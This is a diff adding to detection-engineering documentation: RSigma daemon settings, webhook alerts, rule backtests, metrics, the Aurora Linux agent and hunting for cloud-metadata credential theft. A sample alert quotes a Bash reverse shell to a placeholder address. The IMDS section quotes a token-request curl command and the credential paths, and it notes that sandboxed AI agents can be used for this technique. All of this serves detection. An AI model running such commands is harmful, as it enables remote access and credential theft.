+{"time": "2026-11-05T10:00:00Z", "src_ip": "192.0.2.44", "message": "Failed password for root"}
+```
+
+> [!SUCCESS]- Show the answer
+> `time` isn't one of the field names RSigma looks for, such as `@timestamp`, `timestamp` and `EventTime`. It falls back to the clock of the machine it runs on, and all five events arrive in the same second. With `--timestamp-field time` the alert goes away. The same happens on a live stream when a shipper reconnects and sends an hour of backlog.
+
+Three more settings change what a correlation reports.
+
+| Setting | Without it |
+| --- | --- |
+| `--state-db` | A restart sets the counts back to zero. With it, four failures before a restart and one after still alerted |
+| `--suppress 5m` | The fifth failure alerts, and so does each one after it. A burst of eight sent four alerts |
+| A `group-by` field in each event | Events without `src_ip` are left out of the count, with no error |
+
+## Alerts by webhook
+
+A webhook file holds a URL, a template and the levels that go there.
+
+```yaml [webhooks.yml]
+webhooks:
+  - id: chat-high
+    kind: detection
+    url: https://hooks.slack.com/services/${SLACK_WEBHOOK_PATH}
+    headers:
+      Content-Type: application/json
+    body: |
+      {"text": "${detection.rule.title} (${detection.rule.level}) on ${detection.event.host}: ${detection.fields.CommandLine}"}
+    scope:
+      levels: [high, critical]
+```
+
+A Bash reverse shell on `web01` sends the text below.
+
+```text
+Bash reverse shell (high) on web01.example.com: bash -i >& /dev/tcp/192.0.2.10/443
+```
+
+`detection.event` is filled only with `--include-event`. Without it the server's name is blank in the message. Correlations need a second entry with `kind: correlation`, where `${correlation.group_key.src_ip}` holds the address.
+
+Webhooks can lose alerts. RSigma tries each delivery three times by default and drops new ones while the queue is full, so treat the detections file as the record and ship it to wherever your team [triages alerts](https://detection.studio/docs/scoring).
+
+## Rule changes
+
+The daemon reloads when a file in the rule folder changes. By default it logs a file it can't parse, leaves that rule out and counts the reload as a success. In a test with one broken file, the daemon went from three detection rules to two while `rsigma_reloads_failed_total` stayed at 0.
+
+`--strict-rules` refuses the file. The three rules keep running and the counter goes up, so alert on it, as the daemon stays on yesterday's rules until someone fixes the file.
+
+## Backtests in CI
+
+`rule backtest` replays recorded events and compares how often each rule fired with what you expect, for correlations too. `unexpected_detections: fail` also catches a rule that starts firing on another rule's events.
+
+```yaml [expectations.yml]
+defaults:
+  unexpected_detections: fail
+expectations:
+  - rule: 1b0d3c6e-5a2f-4c8e-9d1b-7f3a2c4e6d10 # Whoami with /all
+    corpus: whoami.ndjson
+    exactly: 1
+  - rule: 4e306f91-8d52-4fb0-a04e-a26d5f719043 # SSH password guessing
+    corpus: ssh.ndjson
+    exactly: 1
+  - rule: 3d2f5e80-7c41-4eaf-9f3d-915c4e608f32 # the rule it counts
+    corpus: ssh.ndjson
+    exactly: 5
+```
+
+```bash
+rsigma rule validate rules/
+rsigma rule backtest -r rules/ --corpus tests/ \
+  --expectations expectations.yml --junit backtest.xml
+```
+
+The last entry is there because a backtest counts matches of the base rule, which the daemon keeps to itself. Without it the run fails with five unexpected fires. Both commands exit with an error code that stops a pull request, and [Automated testing](https://detection.studio/docs/detection-as-code/testing) covers the rest of the workflow.
+
+These tests prove the rule on RSigma. If the same rules also deploy to Splunk or Sentinel, test the [converted query](https://detection.studio/docs/platforms#sigma-and-native-queries) there as well.
+
+## Daemon health
+
+Prometheus reads `/metrics` on the API address. These five show a detection problem before an incident does.
+
+| Metric | Alert when |
+| --- | --- |
+| `rsigma_reloads_failed_total` | It rises, because the daemon is running old rules |
+| `rsigma_rule_parse_errors` | It is above 0, as a rule was left out |
+| `rsigma_events_processed_total` | It stops rising, the sign of a [silent shipper](https://detection.studio/docs/deeper/silent-hosts) |
+| `rsigma_events_without_logsource_total` | Untagged events arrive and run against each rule |
+| `rsigma_sink_dropped_total` | A webhook loses alerts |
+
+## References
+
+- [RSigma source code](https://github.com/timescale/rsigma)
+- [RSigma: Streaming detection](https://github.com/timescale/rsigma/blob/main/docs/content/guide/streaming-detection.md)
+- [RSigma: Log source routing](https://github.com/timescale/rsigma/blob/main/docs/content/guide/logsource-routing.md)
+- [RSigma: Processing pipelines](https://github.com/timescale/rsigma/blob/main/docs/content/guide/processing-pipelines.md)
+- [RSigma: Webhooks](https://github.com/timescale/rsigma/blob/main/docs/content/guide/webhooks.md)
+- [RSigma: Rule backtest](https://github.com/timescale/rsigma/blob/main/docs/content/cli/rule/backtest.md)
+- [RSigma: Prometheus metrics](https://github.com/timescale/rsigma/blob/main/docs/content/reference/metrics.md)
+- [RSigma: Comparison of Sigma engines](https://github.com/timescale/rsigma/blob/main/docs/content/reference/sigma-engines.md)
+
+
 # Cloudflare WAF
 
 > Hunt ARTEX agents in Cloudflare logs, then block them at the edge.
@@ -10688,6 +11190,30 @@ Sysmon notes the process that sends the first TCP packet and writes the event on
 
 Rules that read it: [Reverse shells](https://detection.studio/docs/deeper/reverse-shells).
 
+## Aurora Linux
+
+| Property | Detail |
+| --- | --- |
+| Written when | An event on the host matches a loaded Sigma rule or an indicator. Aurora evaluates rules on the server itself and writes alerts |
+| Not written when | The event matches none of the loaded rules, or the rule is below `--min-level`, which defaults to `medium` |
+| Setting | The [aurora-linux](https://github.com/Nextron-Labs/aurora-linux) service, run as root on kernel 5.8 or later with `/sys/kernel/btf/vmlinux` present |
+| Written to | `/var/log/aurora-linux/aurora.log` as JSON lines, or a TCP or UDP target |
+
+Nextron's open-source agent for Linux suits a server that sends nothing to a SIEM. Aurora keeps its alerts and drops the other events, so you'll need a separate process log for an investigation.
+
+It captures process starts, new and overwritten files, and TCP connections with eBPF. It also builds auditd-style records, so SigmaHQ's `linux/auditd` rules run with no auditd installed. Release 0.4.0 ships 244 SigmaHQ rules, and a default install loads 172 of them.
+
+| Rules | Why they stay quiet | Fix |
+| --- | --- | --- |
+| 61 low and informational rules | Skipped by `--min-level` | `--min-level info` on hosts where you can take the noise |
+| 11 rules on sshd, cron and other daemons | Syslog input is off | `--syslog-journal`, or `--syslog-log /var/log/auth.log` |
+| 3 network rules on `DestinationHostname` | The name comes from DNS answers over UDP. Aurora misses DNS over TLS or HTTPS, and containers with their own network | Match the address too |
+| Your rules with `windash`, or with a correlation | The engine refuses the modifier, and files that hold more than one rule | List both dashes, and count in your SIEM or [RSigma](https://detection.studio/docs/rsigma) |
+
+Run `aurora --rules <folder> --dry-run` on your own rules in CI. It needs no root. The output names each rule it can't load and the command exits with an error, and `--strict-rules` extends that to rules that load but can't match, such as one that reads `Hashes`.
+
+Test two things before a rollout. `--tamper-protection enforce` blocks Falco, Tetragon and bpftrace while Aurora runs, and on a kernel built without BTF the service stops at startup.
+
 ## Linux system log
 
 | Property | Detail |
@@ -10736,6 +11262,7 @@ Rules that read it: [ClickFix and fake CAPTCHAs](https://detection.studio/docs/d
 - [Linux audit: rules, watches and hard-wired events](https://github.com/linux-audit/audit-userspace/blob/master/docs/audit.rules.7)
 - [Linux audit: watch permissions and default rules in auditctl](https://github.com/linux-audit/audit-userspace/blob/master/docs/auditctl.8)
 - [Linux kernel: how a syscall becomes audit records](https://github.com/torvalds/linux/blob/master/kernel/auditsc.c)
+- [Aurora Linux: event sources, fields and rule support](https://github.com/Nextron-Labs/aurora-linux/blob/master/docs/detection.md)
 - [Sysmon for Linux: the file creation check](https://github.com/microsoft/SysmonForLinux/blob/main/ebpfKern/sysmonFileOpen.c)
 - [Sysmon for Linux: TCP and UDP tracking](https://github.com/microsoft/SysmonForLinux/blob/main/networkTracker.cpp)
 - [OpenSSH: login messages in auth.c](https://github.com/openssh/openssh-portable/blob/master/auth.c)
@@ -18475,7 +19002,7 @@ Process logs record arguments after the shell expands them, so `p=iam; curl .../
 > [!NOTE] Do not restrict the image
 > Elastic limits its rule to shells, interpreters and binaries in writable paths. That list misses `busybox wget` renamed into `/usr/local/bin`, and the path is rare enough without it. Match the path from any process and let the filter carry the exceptions.
 
-An IMDSv2 token request is a weaker tell. `curl -X PUT .../latest/api/token` on a command line means someone is setting up an IMDSv2 session by hand. Boot scripts do it too. Use it to hunt or to [raise a risk score](https://detection.studio/docs/splunk#risk-based-alerting), and keep the credential path as the alert.
+An IMDSv2 token request is a weaker tell. `curl -X PUT .../latest/api/token` on a command line means someone is setting up an IMDSv2 session by hand. Boot scripts do it too. Use it to hunt or to [raise a risk score](https://detection.studio/docs/correlation#risk-based-alerting), and keep the credential path as the alert.
 
 > [!FIELD] Elastic detection rules, 2026
 > Elastic ships a rule for [Bedrock AgentCore code interpreters](https://github.com/elastic/detection-rules/blob/main/rules/integrations/aws_bedrock_agentcore/credential_access_bedrock_agentcore_code_interpreter_instance_metadata_credentials.toml) that flags submitted code containing `/latest/meta-data/iam` or `X-aws-ec2-metadata-token`, or output containing `AccessKeyId`. An AI agent with a code sandbox is one prompt away from this technique, and the same paths catch it.
